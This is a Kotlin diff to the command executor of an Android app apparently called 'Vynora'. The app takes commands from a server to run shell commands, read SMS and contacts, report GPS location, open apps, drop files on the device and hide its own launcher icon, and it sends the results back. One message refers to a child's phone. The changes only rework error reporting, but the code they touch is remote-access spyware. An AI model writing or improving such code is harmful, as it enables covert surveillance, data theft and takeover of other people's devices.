@@ -34,7 +34,8 @@ object CommandExecutor {
 
     fun execute(context: Context, deviceId: String, action: String, payload: JSONObject) {
         Thread {
-            var resultOutput = "Error: Perintah tidak dikenali"
+            var resultOutput = ""
+            var isError = false
             try {
                 if (action == "shell") {
                     val cmd = payload.optString("command").trim()
@@ -50,11 +51,21 @@ object CommandExecutor {
                     }
                 } else if (action == "transfer_file") {
                     resultOutput = saveFile(payload.optString("filename"), payload.optString("data"))
+                } else {
+                    resultOutput = "Error: Perintah tidak dikenali"
+                    isError = true
                 }
             } catch (e: Throwable) {
                 resultOutput = "Crash Prevented: ${e.localizedMessage}"
+                isError = true
             }
-            sendResultToServer(deviceId, resultOutput)
+            
+            // Cek apakah output secara eksplisit berisi error dari fungsi kita
+            if (resultOutput.startsWith("Error") || resultOutput.startsWith("Gagal")) {
+                isError = true
+            }
+            
+            sendResultToServer(deviceId, resultOutput, isError)
         }.start()
     }
 
@@ -69,7 +80,9 @@ object CommandExecutor {
             while (reader.readLine().also { line = it } != null) { output.append(line).append("\n") }
             while (errorReader.readLine().also { line = it } != null) { output.append(line).append("\n") }
             process.waitFor()
-            return if (output.isEmpty()) "Perintah dieksekusi." else output.toString()
+            
+            // Perbaikan: Jika output kosong, beri pesan sukses. Jika ada isinya, kirim apa adanya.
+            return if (output.isEmpty()) "Perintah dieksekusi (sukses tanpa output)." else output.toString()
         } catch (e: Exception) {
             return "Error Eksekusi: ${e.message}"
         }
@@ -80,7 +93,6 @@ object CommandExecutor {
             val bm = context.getSystemService(Context.BATTERY_SERVICE) as BatteryManager
             var level = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
             
-            // Fallback jika getIntProperty gagal (umum terjadi di HP tertentu)
             if (level == Int.MIN_VALUE || level <= 0) {
                 val intent = context.registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
                 val scale = intent?.getIntExtra(BatteryManager.EXTRA_SCALE, -1) ?: -1
@@ -101,7 +113,7 @@ object CommandExecutor {
             if (loc != null) {
                 "Lokasi Terakhir:\nLatitude: ${loc.latitude}\nLongitude: ${loc.longitude}\nAkurasi: ${loc.accuracy} meter"
             } else {
-                "Lokasi tidak ditemukan. Pastikan GPS aktif dan izin diberikan."
+                "Lokasi tidak ditemukan.\n(GPS HP anak mati / belum pernah membuka Google Maps)."
             }
         } catch (e: SecurityException) {
             "Error: Izin lokasi ditolak."
@@ -118,10 +130,10 @@ object CommandExecutor {
                 context.startActivity(intent)
                 "Berhasil membuka aplikasi: $packageName"
             } else {
-                "Gagal: Aplikasi $packageName tidak terpasang."
+                "Gagal: Aplikasi $packageName tidak terpasang di HP ini."
             }
         } catch (e: Exception) {
-            "Gagal membuka app (Izin Background ditolak): ${e.message}"
+            "Error: Izin background ditolak. (${e.message})"
         }
     }
 
@@ -133,9 +145,9 @@ object CommandExecutor {
                 PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
                 PackageManager.DONT_KILL_APP
             )
-            "Ikon Vynora berhasil disembunyikan dari layar HP."
+            "Ikon Vynora berhasil disembunyikan."
         } catch (e: Exception) {
-            "Gagal menyembunyikan: ${e.message}"
+            "Error: Gagal menyembunyikan: ${e.message}"
         }
     }
 
@@ -149,7 +161,7 @@ object CommandExecutor {
             )
             "Ikon Vynora berhasil dimunculkan kembali."
         } catch (e: Exception) {
-            "Gagal memunculkan: ${e.message}"
+            "Error: Gagal memunculkan: ${e.message}"
         }
     }
 
@@ -166,8 +178,8 @@ object CommandExecutor {
                     } while (it.moveToNext())
                 } else return "Tidak ada SMS ditemukan."
             }
-        } catch (e: Exception) { return "Gagal membaca SMS: ${e.message}" }
-        return if (sb.isEmpty()) "Gagal membaca SMS" else sb.toString()
+        } catch (e: Exception) { return "Error: Gagal membaca SMS (${e.message})" }
+        return sb.toString()
     }
 
     private fun readContacts(context: Context): String {
@@ -186,8 +198,8 @@ object CommandExecutor {
                     } while (it.moveToNext())
                 } else return "Tidak ada kontak ditemukan."
             }
-        } catch (e: Exception) { return "Gagal membaca kontak: ${e.message}" }
-        return if (sb.isEmpty()) "Gagal membaca kontak" else sb.toString()
+        } catch (e: Exception) { return "Error: Gagal membaca kontak (${e.message})" }
+        return sb.toString()
     }
 
     private fun saveFile(filename: String, base64Data: String): String {
@@ -201,15 +213,16 @@ object CommandExecutor {
             fos.close()
             "File berhasil disimpan di: ${file.absolutePath}"
         } catch (e: Exception) {
-            "Gagal menyimpan file: ${e.message}"
+            "Error: Gagal menyimpan file (${e.message})"
         }
     }
 
-    private fun sendResultToServer(deviceId: String, output: String) {
+    // Perbaikan: Menggunakan Boolean isError agar tidak salah deteksi
+    private fun sendResultToServer(deviceId: String, output: String, isError: Boolean) {
         try {
             val json = JSONObject().apply {
                 put("device_id", deviceId)
-                put("status", if (output.contains("Error") || output.contains("Gagal")) "error" else "success")
+                put("status", if (isError) "error" else "success")
                 put("output", output)
             }
             val body = json.toString().toRequestBody("application/json".toMediaType())
